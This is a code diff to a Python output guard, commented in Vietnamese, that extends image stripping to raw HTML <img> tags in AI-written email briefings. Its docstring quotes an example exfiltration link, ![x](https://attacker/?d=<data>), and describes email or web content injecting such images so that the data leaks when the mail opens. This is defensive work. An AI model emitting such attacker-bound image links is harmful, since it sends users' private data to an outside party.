@@ -39,11 +39,12 @@ def redact_secrets(text: str) -> tuple[str, list[str]]:
     return text, found
 
 
-_MD_IMAGE = re.compile(r"!\[[^\]]*\]\([^)]*\)")
+# mistletoe giữ nguyên HTML thô và DOMPurify vẫn cho <img>: gỡ cả hai dạng ảnh.
+_MD_IMAGE = re.compile(r"!\[[^\]]*\]\([^)]*\)|<img\b[^>]*>", re.IGNORECASE)
 
 
 def sanitize_output(text: str) -> tuple[str, list[str]]:
-    """Output guard: che secret + gỡ ảnh markdown. Briefing được gửi đi dưới dạng HTML (mistletoe): ảnh tự tải khi
+    """Output guard: che secret + gỡ ảnh. Briefing được gửi đi dưới dạng HTML (mistletoe): ảnh tự tải khi
     mở mail, nên ![x](https://attacker/?d=<dữ liệu>) do email/web cài vào là kênh đẩy dữ liệu ra ngoài."""
     text, found = redact_secrets(text)
     if _MD_IMAGE.search(text):
